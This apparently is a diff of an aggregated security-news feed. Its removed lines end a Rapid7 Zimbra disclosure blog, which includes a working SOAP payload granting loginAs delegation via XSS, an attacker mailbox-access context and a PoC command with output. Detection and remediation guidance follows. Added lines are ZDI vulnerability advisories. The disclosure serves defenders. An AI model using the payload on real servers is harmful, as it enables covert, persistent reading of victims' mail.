-The web client's delegation controls offer only sendAs and sendOnBehalfOf for sending mail. They provide no option to grant mailbox access through loginAs. The original GrantRightsRequest handler checks that the request runs as the account owner, then calls handleACE() to parse each requested access-control entry (ACE):
-
-// GrantRights.handleACE(), before ZCS 10.1.20 // ... method declaration omitted ... UserRight right = RightManager.getInstance() .getUserRight(eACE.getAttribute("right")); // [0] caller-selected right GranteeType gtype = GranteeType.fromCode(eACE.getAttribute("gt")); // ... grantee resolution and deny modifier omitted ... return new ZimbraACE(zid, gtype, right, rightModifier, secret); // [1] ACE constructed
-
-At [0], getUserRight() resolves any registered user right, including loginAs. The ACE returned at [1] goes back to GrantRights.handle(), which passes it to ACLUtil.grantRight() for storage in LDAP. There is no restriction on the requested right between that lookup and the write.
-
-The fix protects only GrantRightsRequest
-
-ZCS 10.1.20 added the following rejection after GrantRightsRequest resolves the canonical right:
-
-// GrantRights.handleACE(), ZCS 10.1.20 // ... method declaration omitted ... UserRight right = RightManager.getInstance() .getUserRight(eACE.getAttribute("right")); GrantRights.checkIfRightIsLoginAsRight(right.getName()); // [2] loginAs rejected // ... remaining ACE construction omitted ...
-
-The helper at [2] throws service.PERM_DENIED for loginAs. However, the older GrantPermissionRequest is still available through a separate mail-service handler. This independently implemented bypass is tracked as CVE-2026-137843. Its own parser performs the same unrestricted lookup and never calls the new helper:
-
-// GrantPermission.handleACE(), ZCS 10.1.20 // ... method declaration omitted ... UserRight right = RightManager.getInstance() .getUserRight(eACE.getAttribute("right")); // [3] no loginAs check GranteeType gtype = GranteeType.fromCode(eACE.getAttribute("gt")); // ... grantee resolution and deny modifier omitted ... return new ZimbraACE(zid, gtype, right, rightModifier, secret); // [4] ACE constructed
-
-Changing the request from GrantRightsRequest to GrantPermissionRequest therefore reaches [3], returns an ACE at [4] and writes it through the same ACL function.
-
-Zimbra's SOAP reference documents only viewFreeBusy and invite for this request's right field. Accepting loginAs is not required by that interface.
-
-Exploitation
-
-Figure 12: XSS creates the grant; later mailbox access uses the attacker's own credentials.
-
-JavaScript running in the victim's Zimbra origin reads the CSRF token held by the client and sends an authenticated POST to /service/soap/GrantPermissionRequest containing:
-
-<GrantPermissionRequest xmlns="urn:zimbraMail"> <ace right="loginAs" gt="usr" d="attacker@lab.local"/> </GrantPermissionRequest>
-
-The browser supplies the victim session cookie automatically, while the script adds the CSRF header. On ZCS 10.1.20, GrantPermissionRequest returned HTTP 200 with GrantPermissionResponse and stored the ACE, whereas an equivalent GrantRightsRequest returned service.PERM_DENIED.
-
-The COUNTER-to-delegation PoC performs the grant from one message selection in Classic's right-side reading-pane layout. The attacker then authenticates normally with their own credentials and selects the victim in the SOAP context:
-
-<context xmlns="urn:zimbra"> <authToken>ATTACKER_OWN_TOKEN</authToken> <account by="name">victim@lab.local</account> </context>
-
-With that context, a SearchRequest for in:inbox returns the victim's messages rather than the attacker's. The standalone Python PoC signs in using only the attacker's credentials and lists the victim's Inbox:
-
-python3 pocs/CVE-2026-137843/grantrights_loginas_delegation.py \ --target https://mail.lab.local --mode exploit \ --owner victim@lab.local \ --grantee attacker@lab.local --grantee-pass '<attacker-password>' \ --insecure --action inbox [1] Authenticating as grantee (attacker@lab.local) ... [+] Authenticated [+] 10 messages in victim@lab.local's Inbox [... two delivery-failure subjects omitted ...] Revised supplier payment deadline Final supplier payment schedule Quarterly payment authorization Confidential acquisition terms [... remaining subjects omitted ...]
-
-Classic's Preferences > Accounts > Delegates view reported no results while the grant was active. Owner or administrator rights queries could see and revoke it, but the normal client interface did not expose it to the victim.
-
-Figure 13: Classic's Delegates list while the grant is active.
-
-Impact
-
-The attacker can access the mailbox from fresh sessions authenticated with their own credentials, without triggering the XSS again. Changing the victim's password or revoking their sessions does not remove the LDAP entry, so fresh attacker sessions retain access until the grant is revoked.
-
-Fix
-
-The patch in ZCS 10.1.20 blocks the original GrantRightsRequest path. The separate GrantPermissionRequest bypass has no confirmed fixed release.
-
-Combining the findings
-
-The attacks above can arrive from an external sender, but an attacker who controls a Zimbra account in the target's domain can also make the messages look like mail from a trusted colleague. Zimbra's authenticated SMTP service accepts a forged From address in that same domain; the message then comes from the organization's SPF-authorized server and receives its configured aligned DKIM signature, so DMARC can pass.
-
-Part 1's email impersonation flaw (CVE-2026-73571) provides another delivery route through Zimbra's application API. With one ordinary account, an attacker can impersonate an HR, IT or CEO account on the same mailbox server and distribute XSS-bearing share invitations to employees across the organization. Zimbra also places a copy in the selected sender's Sent folder.
-
-Naming the same person as the share's grantor makes the invitation look like a genuine request from that colleague, even though no share exists. Clicking Accept Share runs the payload before the server processes the final acceptance, allowing the script to grant persistent access to the attacker's account.
-
-These are four of the 17 XSS vulnerabilities Rapid7 found during this assessment. Part 3 will follow these browser payloads into Zimbra's document services, where separate server-side vulnerabilities allow code execution as the zimbra operating-system user. Part 4 will cover four local privilege-escalation flaws and demonstrate one combination that takes an attacker from a malicious email to root access.
-
-Remediation
-
-Upgrade ZCS to the latest supported release. ZCS 10.1.21 fixes CVE-2026-93641, CVE-2026-93642 and CVE-2026-93647. ZCS 10.1.22, released on December 2, updates NGINX but leaves the remaining calendar, Scheduler and legacy delegation flaws unchanged. Consult the tracker and Zimbra advisory for subsequent fixes.
-
-Upgrading does not remove objects created before the update. Administrators should review account ACLs for loginAs grants, remove any entry that was not deliberately assigned, and monitor these grants outside the Delegates interface. Password changes and session revocation alone do not end that access.
-
-The remaining findings require further vendor fixes. The tracker will be updated as corrected releases become available.
-
-Detection and incident response
-
-Preserve the delivered message and its structured MIME parts. For suspicious Calendar changes, compare the RFC From, METHOD, UID, SEQUENCE, ORGANIZER and ATTENDEE and, where SMTP AUTH was used, the submitting account. The RFC sender alone is not reliable attribution when a compromised account submitted the message through Zimbra.
-
-Decode stored xml/x-zimbra-share parts and compare the supplied grantor, grantee and link IDs with authoritative share grants. HTML metacharacters in grantor fields are suspicious regardless of whether the asserted object exists. A markup-bearing quoted From on METHOD:COUNTER is a direct indicator for CVE-2026-93647; the same pattern in a METHOD:REQUEST organizer is a direct indicator for CVE-2026-93648.
-
-Stored loginAs grants can be found directly in LDAP, regardless of how the attacker encoded the SOAP request. Run this as the Unix zimbra account:
-
-/opt/zimbra/bin/zmprov -l sa '(zimbraACE=*loginAs)'
-
-For each result, inspect zmprov -l ga account@example.com zimbraACE, resolve the grantee UUID and compare the grant with approved delegation records. The tracker includes the full query, example output and log search. A stored grant is stronger evidence than a literal loginAs match in an HTTP body, which can be evaded with XML character references or JSON Unicode escapes.
-
-For suspected browser compromise, do not stop after expiring sessions or resetting a password. Inventory effective loginAs ACEs and Sieve rules, compare them with expected delegation and forwarding policy, and revoke malicious state. The client may not expose either form of persistence in the interface the user normally checks.
+2026-12-03 - Advisory Updated
 
 Credit
 
-The assessment was conducted by Jonah Burgess (CryptoCat), Senior Security Researcher at Rapid7, in accordance with Rapid7's vulnerability disclosure policy.
+Bobby Gould (@bobbygould5) of Trend Zero Day Initiative
 
-Disclosure timeline
+### [ZDI-26-1168: AOMEI Cyber Backup Hardcoded Cryptographic Key Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1168/)
+2026-12-03 · ZDI Published Advisories
+Evidence: first-party · single source · full text
 
-April 17, 2026: Rapid7 submitted its first report of 23 vulnerabilities to Zimbra, including the three iCalendar findings and the original loginAs delegation flaw.
+> Vulnerability Details This vulnerability allows remote attackers to escalate privileges on affected installations of AOMEI Cyber Backup
 
-July 20, 2026: ZCS 10.1.20 blocked the original CVE-2026-50054 request path.
+Vulnerability Details
 
-August 19, 2026: Rapid7 submitted a second report of 32 new findings, including the four XSS vulnerabilities covered here and the bypass of the CVE-2026-50054 fix.
+This vulnerability allows remote attackers to escalate privileges on affected installations of AOMEI Cyber Backup. Authentication is required to exploit this vulnerability.
 
-August 31, 2026: Rapid7 and Zimbra conferred via video call to prioritize remediation and discuss patch verification.
+The specific flaw exists within the handling of JWT tokens. The issue results from the use of a hardcoded cryptographic key. An attacker can leverage this vulnerability to escalate privileges to an administrator account.
 
-September 8, 2026: Rapid7 submitted a third report containing 25 lower-priority findings.
+Additional Details
 
-September 17–18, 2026: Zimbra requested 90 days from receipt of the August report before publication of full technical details. Rapid7 agreed to hold those details until November 23, 2026.
+AOMEI has issued an update to correct this vulnerability. More details can be found at: https://www.aomeitech.com/company/security/bulletin-acb-1126.html
 
-September 24, 2026: ZCS 10.1.21 fixed CVE-2026-93641, CVE-2026-93642 and CVE-2026-93647. Rapid7 presented selected findings and attack chains at BruCON in Signed, Sealed, Compromised: Weaponizing Enterprise Mail Infrastructure.
+Disclosure Timeline
 
-September 29, 2026: Rapid7 notified Zimbra that four CVE records had been published for findings listed as patched in its advisories.
+2026-02-25 - Vulnerability reported to vendor
 
-October 23, 2026: Rapid7 shared the published CVE records, revised scores and record scopes, and requested clarification of the previously reported data-source SSRF duplicate.
-
-October 30, 2026: Zimbra requested clarification of several revised CVSS scores and the remaining disclosure schedule.
-
-November 4, 2026: Rapid7 supplied the scoring rationale, PoCs and additional test results, confirmed that technical publication would begin after the agreed November 23 hold, and committed to advance notice of specific publication dates.
-
-November 27, 2026: Rapid7 shared updated CVE details for the previously reported findings, followed up on outstanding duplicate and patch-status questions, and confirmed the December 2, 9 and 16 publication schedule.
-
-December 2, 2026: Zimbra released ZCS 10.1.22, which addresses NGINX vulnerabilities but adds no fixes for the outstanding findings reported by Rapid7.
-
-December 2, 2026: This disclosure blog. Rapid7 published the full technical details and PoCs for the vulnerabilities reported on April 17th and August 19th.
+2026-12-03 - Coordinated public release of advisory
 
 ### [Django4shell (CVE 2026 124827) Why GeoDjango Apps Patched In August Still Need An Update](https://snyk.io/blog/django4shell-cve-2026-124827-geodjango-rasterfield/)
 2026-12-02 · Snyk Blog · Snyk
@@ -37703,6 +39651,188 @@ Stay on top of the latest vulnerability research by adding JFrog Security Resear
 
 NOTE: The code samples used in this blog are illustrations provided as-is for educational purposes only and are not for production use.
 
+### [ZDI-26-1167: Apache Pinot ingestFromURI Exposed Dangerous Method Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1167/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Apache Pinot
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Apache Pinot. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the copyToLocalFile method. The issue results from an exposed dangerous method. An attacker can leverage this vulnerability to disclose information in the context of the service account.
+
+Additional Details
+
+Apache has issued an update to correct this vulnerability. More details can be found at: https://lists.apache.org/thread/wy2qgxxvzgb90c1z1c0704zf2py72zdz
+
+Disclosure Timeline
+
+2026-05-28 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+### [ZDI-26-1166: Oracle Autonomous AI Database APEX find_item_by_id Missing Authorization Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1166/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of APEX page items. The issue results from the lack of authorization prior to allowing access to functionality. An attacker can leverage this vulnerability to disclose information in the context of the database.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-11-13 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+2026-12-01 - Advisory Updated
+
+Credit
+
+sangoo jeong and crixer(@pwning_me)
+
+### [ZDI-26-1165: (Pwn2Own) Microsoft Windows win32kfull Heap-based Buffer Overflow Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1165/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of Microsoft Windows. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the win32kfull driver. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of SYSTEM.
+
+Additional Details
+
+Microsoft has issued an update to correct this vulnerability. More details can be found at: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-50489
+
+Disclosure Timeline
+
+2026-05-21 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+### [ZDI-26-1164: Foxit PDF Reader PDF File Parsing Out-Of-Bounds Read Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1164/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Foxit PDF Reader
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Foxit PDF Reader. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of PDF files. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Foxit has issued an update to correct this vulnerability. More details can be found at: https://www.foxit.com/support/security-bulletins/
+
+Disclosure Timeline
+
+2026-09-16 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+### [ZDI-26-1163: GIMP XPM File Parsing Vulnerable Third-Party Component Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1163/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of GIMP
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of GIMP. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The issue results from the use of a vulnerable version of libXpm. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+GIMP has issued an update to correct this vulnerability. More details can be found at: https://gitlab.gnome.org/GNOME/gimp/-/commit/22d5f4c13521096cc71a8feb2f40df9774982a63
+
+Disclosure Timeline
+
+2026-03-31 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+### [ZDI-26-1162: AutomationDirect C-More EA9 EAP9 File Parsing Memory Corruption Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1162/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of AutomationDirect C-More EA9
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of AutomationDirect C-More EA9. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EAP9 files. The issue results from the lack of proper validation of user-supplied data, which can result in a memory corruption condition. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+AutomationDirect has issued an update to correct this vulnerability. More details can be found at: https://www.cisa.gov/news-events/ics-advisories/icsa-26-328-01
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+### [ZDI-26-1161: Autodesk Fusion F3D File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1161/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk Fusion
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk Fusion. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of F3D files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0027
+
+Disclosure Timeline
+
+2026-09-09 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
+### [ZDI-26-1160: Autodesk Fusion F3D File Parsing Heap-based Buffer Overflow Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1160/)
+2026-12-01 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk Fusion
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Autodesk Fusion. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of F3D files. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Autodesk has issued an update to correct this vulnerability. More details can be found at: https://www.autodesk.com/trust/security-advisories/adsk-sa-2026-0027
+
+Disclosure Timeline
+
+2026-09-09 - Vulnerability reported to vendor
+
+2026-12-01 - Coordinated public release of advisory
+
 ### [ThreatLabz 2026 Report: Routers, Cameras, and Decade-Old Bugs – Inside the 2026 IoT/OT Threat Increase](https://www.zscaler.com/blogs/security-research/threatlabz-2026-report-routers-cameras-and-decade-old-bugs-inside-2026-iot)
 2026-11-30 · Zscaler ThreatLabz · Zscaler
 Evidence: first-party · single source · full text
@@ -37791,6 +39921,52 @@ Sam isn’t pretending to know exactly how the future of AI-generated software w
 
 About the series: JFrog’s Leap Frog Leaders celebrates the technology executives shaping what’s next. As part of JFrog’s Built for That campaign, these conversations explore the leadership philosophies, bold decisions, and engineering challenges behind building a more innovative and trusted digital future.
 
+### [Verified U.S. public sector cyber defenders can now find and fix hidden vulnerabilities with Claude Mythos in AWS GovCloud](https://claude.com/resources/articles/claude-mythos-5-2-in-aws-govcloud)
+2026-11-30 · Claude Blog · Microsoft Security
+Evidence: first-party · single source · full text
+
+> This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US)
+
+Verified U.S. public sector security teams can now use Claude Mythos 5.2, Opus 5.5, and Sonnet 5.5 for cyber defense through Amazon Bedrock in AWS GovCloud (US).
+
+This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US). It’s also the first region where approved customers can use Mythos with workloads subject to ITAR.
+
+Account owners and admins can apply to give their security teams access through Anthropic’s Cyber Verification Program.
+
+Finding hidden vulnerabilities beneath the surface
+
+Agencies must protect the services they provide from being disrupted by cyber attacks. This includes critical services that support benefit payments, emergency response, and public health.
+
+When code is checked one service at a time, serious vulnerabilities can remain hidden. This includes vulnerabilities stemming from how systems connect and work together. Several weaknesses that look minor on their own can be linked into an exploit chain that allows attackers to access sensitive information, gain control of systems, or disrupt key services.
+
+Claude helps teams know where they are vulnerable and what to fix first. Mythos 5.2 catches more vulnerabilities than our previous models, and is better at reproducing and fixing them.
+
+“Government security teams have told us they want frontier AI for cyber defense without giving up the controls their missions require. With Claude Mythos 5.2 in AWS GovCloud (US), verified defenders can find and fix vulnerabilities faster, on infrastructure built for ITAR workloads and operated by U.S. citizens,” said Alex Martinez, Director of Global Government Solutions Architecture at AWS.
+
+What cyber defenders have found with Mythos models
+
+A subset of organizations in our earlier limited-access program reported they uncovered at least 129,000 verified software vulnerabilities between April and July 2026.
+
+Booz Allen took part in the program. Using Claude Mythos Preview, one analyst reviewed eight production systems across 138 repositories in twelve days. Booz Allen says a review at that scale would otherwise have taken several months with a larger team.
+
+“To ensure U.S. advantage against adversaries, it’s critical that the government can use cyber models to proactively harden against rapidly evolving threats,” said Brad Medairy, president of national cybersecurity at Booz Allen. “Our research shows that vulnerability discovery remains a clear U.S. advantage over other global models — an important differentiator to maintain.”
+
+Increasing validation and remediation capacity
+
+Mythos can find vulnerabilities and draft fixes, but it takes people who know their systems to verify those findings, decide what matters most, and approve each fix.
+
+As the volume of findings grows, so does that work. Validation is the new bottleneck. IT leaders should plan to increase validation and remediation capacity as they speed up discovery.
+
+Cyber Verification Program now available in AWS GovCloud (US)
+
+To keep advanced capabilities in the hands of defenders, access to Mythos 5.2 in AWS GovCloud (US) is limited to verified organizations through the Cyber Verification Program (“CVP”) and additional eligibility requirements. Not every applicant will qualify.
+
+CVP also covers Claude Opus 5.5 and Sonnet 5.5. These models are already generally available in AWS GovCloud (US), and CVP verification adjusts their cyber safeguards so defenders can do more security work.
+
+Claude Mythos 5.2 is available to verified organizations through Amazon Bedrock in AWS GovCloud (US).
+
+Learn more about Anthropic’s solutions for government or read the AWS announcement.
+
 ### [Finding and fixing an 18-year-old vulnerability in server firmware](https://www.anthropic.com/research/server-firmware-vulnerability)
 2026-11-30 · Anthropic Frontier Red Team
 Evidence: first-party · single source · full text
@@ -37854,52 +40030,6 @@ Conclusion
 The vulnerability is now fixed in the EDK II reference code on GitHub, and we have been coordinating with TianoCore and vendors including AMI, Insyde, AMD, Intel, Dell, and Supermicro. The fix still has to move downstream into vendors’ firmware and across product lines. Given the complexity of the UEFI ecosystem and how long similar vulnerabilities have taken to patch in the past, we expect this process to take months.
 
 That time frame is not unique to this flaw. Traditional vulnerability response processes for system firmware are struggling to keep pace with AI-powered vulnerability discovery. New approaches to coordination, testing, mitigation, and security updates are needed to address the growing threat of AI-enabled attacks. Anthropic is investing significantly in proactively hardening foundational system firmware, including through disclosures like this one. As industry-wide discussions about improving firmware security response continue, we will keep working with TianoCore, firmware vendors, and Akrites to help fixes reach machines sooner.
-
-### [Verified U.S. public sector cyber defenders can now find and fix hidden vulnerabilities with Claude Mythos in AWS GovCloud](https://claude.com/resources/articles/claude-mythos-5-2-in-aws-govcloud)
-2026-11-30 · Claude Blog · Microsoft Security
-Evidence: first-party · single source · full text
-
-> This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US)
-
-Verified U.S. public sector security teams can now use Claude Mythos 5.2, Opus 5.5, and Sonnet 5.5 for cyber defense through Amazon Bedrock in AWS GovCloud (US).
-
-This is the first time Claude Mythos, Anthropic’s most advanced cybersecurity model, is available in AWS GovCloud (US). It’s also the first region where approved customers can use Mythos with workloads subject to ITAR.
-
-Account owners and admins can apply to give their security teams access through Anthropic’s Cyber Verification Program.
-
-Finding hidden vulnerabilities beneath the surface
-
-Agencies must protect the services they provide from being disrupted by cyber attacks. This includes critical services that support benefit payments, emergency response, and public health.
-
-When code is checked one service at a time, serious vulnerabilities can remain hidden. This includes vulnerabilities stemming from how systems connect and work together. Several weaknesses that look minor on their own can be linked into an exploit chain that allows attackers to access sensitive information, gain control of systems, or disrupt key services.
-
-Claude helps teams know where they are vulnerable and what to fix first. Mythos 5.2 catches more vulnerabilities than our previous models, and is better at reproducing and fixing them.
-
-“Government security teams have told us they want frontier AI for cyber defense without giving up the controls their missions require. With Claude Mythos 5.2 in AWS GovCloud (US), verified defenders can find and fix vulnerabilities faster, on infrastructure built for ITAR workloads and operated by U.S. citizens,” said Alex Martinez, Director of Global Government Solutions Architecture at AWS.
-
-What cyber defenders have found with Mythos models
-
-A subset of organizations in our earlier limited-access program reported they uncovered at least 129,000 verified software vulnerabilities between April and July 2026.
-
-Booz Allen took part in the program. Using Claude Mythos Preview, one analyst reviewed eight production systems across 138 repositories in twelve days. Booz Allen says a review at that scale would otherwise have taken several months with a larger team.
-
-“To ensure U.S. advantage against adversaries, it’s critical that the government can use cyber models to proactively harden against rapidly evolving threats,” said Brad Medairy, president of national cybersecurity at Booz Allen. “Our research shows that vulnerability discovery remains a clear U.S. advantage over other global models — an important differentiator to maintain.”
-
-Increasing validation and remediation capacity
-
-Mythos can find vulnerabilities and draft fixes, but it takes people who know their systems to verify those findings, decide what matters most, and approve each fix.
-
-As the volume of findings grows, so does that work. Validation is the new bottleneck. IT leaders should plan to increase validation and remediation capacity as they speed up discovery.
-
-Cyber Verification Program now available in AWS GovCloud (US)
-
-To keep advanced capabilities in the hands of defenders, access to Mythos 5.2 in AWS GovCloud (US) is limited to verified organizations through the Cyber Verification Program (“CVP”) and additional eligibility requirements. Not every applicant will qualify.
-
-CVP also covers Claude Opus 5.5 and Sonnet 5.5. These models are already generally available in AWS GovCloud (US), and CVP verification adjusts their cyber safeguards so defenders can do more security work.
-
-Claude Mythos 5.2 is available to verified organizations through Amazon Bedrock in AWS GovCloud (US).
-
-Learn more about Anthropic’s solutions for government or read the AWS announcement.
 
 ### [CISA Issues Alert After Danfoss Reveals Critical Flaw in Fridge Controllers](https://www.infosecurity-magazine.com/news/cisa-alert-danfoss-critical-flaw/)
 2026-11-26 · Infosecurity Magazine
@@ -40322,6 +42452,1858 @@ Isovalent engineer John Fastabend said at a Linux kernel summit in 2026 that his
 Shirudo's GitHub repository described the project as pre-release, with production use requiring a Linux kernel carrying Shirudo's kernel patches and a TPM 2.0 chip.
 
 OpenAI said it hoped eventually to release shields that had already been tested at the same time flaws were disclosed. It added that the two companies were designing Shirudo so AI agents could investigate flaws, write shields and check that they worked and called automatically generated least-privilege policies a longer-term aim.
+
+### [ZDI-26-1159: X.Org Server PCF Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1159/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to disclose sensitive information on affected installations of X.Org Server. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the BufFileRawSkip function. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated data structure. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of root.
+
+Additional Details
+
+X.Org has issued an update to correct this vulnerability. More details can be found at: https://gitlab.freedesktop.org/xorg/lib/libxfont/-/commit/dc6c313071c8b2929b1bc165e40c8ba62737b576
+
+Disclosure Timeline
+
+2026-09-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1158: X.Org Server libfontenc Encoding File Parsing Improper Validation of Array Index Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1158/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of X.Org Server. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of the row_size field. The issue results from the lack of proper validation of user-supplied data, which can result in a memory access past the end of an allocated array. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+X.Org has issued an update to correct this vulnerability. More details can be found at: https://gitlab.freedesktop.org/xorg/lib/libfontenc/-/commit/5920c6ee144fffff84b62f5b479171f734f15316
+
+Disclosure Timeline
+
+2026-09-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1157: ASUS Control Center Express User Creation Improper Authorization Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1157/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to escalate privileges on affected installations of ASUS Control Center Express
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to escalate privileges on affected installations of ASUS Control Center Express. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the handling of user creation requests. The issue results from improper authorization prior to allowing access to functionality. An attacker can leverage this vulnerability to escalate privileges to resources normally protected from the user.
+
+Additional Details
+
+ASUS has issued an update to correct this vulnerability. More details can be found at: https://www.asus.com/security-advisory/
+
+Disclosure Timeline
+
+2026-08-20 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1156: ASUS Control Center Express Use of Hard-coded Cryptographic Key Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1156/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication of affected installations of ASUS Control Center Express
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authentication of affected installations of ASUS Control Center Express. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of JWT authentication tokens. The issue results from the use of a hard-coded cryptographic key. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+ASUS has issued an update to correct this vulnerability. More details can be found at: https://www.asus.com/security-advisory/
+
+Disclosure Timeline
+
+2026-08-20 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1155: ASUS Control Center Express Use of Hard-coded Cryptographic Key Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1155/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication on affected installations of ASUS Control Center Express
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authentication on affected installations of ASUS Control Center Express. Authentication is not required to exploit this vulnerability.
+
